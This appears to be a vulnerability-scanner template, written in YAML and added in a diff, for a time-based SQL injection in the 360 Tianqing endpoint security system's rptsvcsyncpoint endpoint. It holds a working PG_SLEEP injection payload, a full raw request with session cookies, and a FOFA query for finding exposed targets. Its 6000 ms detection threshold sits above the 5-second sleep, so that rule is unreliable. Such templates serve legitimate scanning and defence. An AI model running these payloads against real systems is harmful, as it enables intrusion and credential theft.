@@ -1,0 +1,90 @@
+Id:
+VulnIde: 'vuln-Tss-0797-2'
+Name: '2-3360-360新天擎终端安全管理系统-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/dp/rptsvcsyncpoint?ccid='';SELECT 15)--'
+    Headers: |-
+      Cookie: SKYLAR6245a4607a3abfe4722059886f=ien9v49n1gjcrclbddvhff0ha3; YII_CSRF_TOKEN=2e12273228599943392e949b3d087f59cfb6d9eas%3A40%3A%22eb58f5f3a2b112f725b645b7d46791fb8fcd5a9c%22%3B
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/api/dp/rptsvcsyncpoint?ccid='';SELECT PG_SLEEP(5)--'
+    Headers: |-
+      Cookie: SKYLAR6245a4607a3abfe4722059886f=ien9v49n1gjcrclbddvhff0ha3; YII_CSRF_TOKEN=2e12273228599943392e949b3d087f59cfb6d9eas%3A40%3A%22eb58f5f3a2b112f725b645b7d46791fb8fcd5a9c%22%3B
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】2-3360-360新天擎终端安全管理系统-SQL
+
+  漏洞描述：
+
+  360新天擎终端安全管理系统/
+  api/dp/rptsvcsyncpoint?ccid=
+  接口存在SQL注入，泄露账号和密码信息。
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  title="360新天擎" 
+
+  漏洞复现:
+
+  payload：
+
+  GET /api/dp/rptsvcsyncpoint?ccid=';SELECT PG_SLEEP(5)-- HTTP/1.1
+
+  Host: XXXXXXXXXXX
+
+  Cache-Control: max-age=0
+
+  Upgrade-Insecure-Requests: 1
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+
+  Accept-Encoding: gzip, deflate
+
+  Accept-Language: zh-CN,zh;q=0.9
+
+  Cookie: SKYLAR6245a4607a3abfe4722059886f=ien9v49n1gjcrclbddvhff0ha3; YII_CSRF_TOKEN=2e12273228599943392e949b3d087f59cfb6d9eas%3A40%3A%22eb58f5f3a2b112f725b645b7d46791fb8fcd5a9c%22%3B
+
+  Connection: close
+
+  效果图:
+
+  参考链接:
+
+  https://blog.csdn.net/weixin_43650289/article/details/115668742?spm=1001.2101.3001.6650.7&utm_medium=distribute.pc_relevant.none-task-blog-2%7Edefault%7EBlogCommendFromBaidu%7ERate-7-115668742-blog-132889165.235%5Ev43%5Econtrol&depth_1-utm_source=distribute.pc_relevant.none-task-blog-2%7Edefault%7EBlogCommendFrom
+  【判定依据（耗时基线）】第二步带延时 payload（`PG_SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-16693）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://blog.csdn.net/weixin_43650289/article/details/115668742?spm=1001.2101.3001.6650.7&utm_medium=distribute.pc_relevant.none-task-blog-2%7Edefault%7EBlogCommendFromBaidu%7ERate-7-115668742-blog-132889165.235%5Ev43%5Econtrol&depth_1-utm_source=distribute.pc_relevant.none-task-blog-2%7Edefault%7EBlogCommendFromBaidu%7ERate-7-115668742-blog-132889165.235%5Ev43%5Econtrol'
+PocType: yaml
+PocNum: 2
+Hash: ""
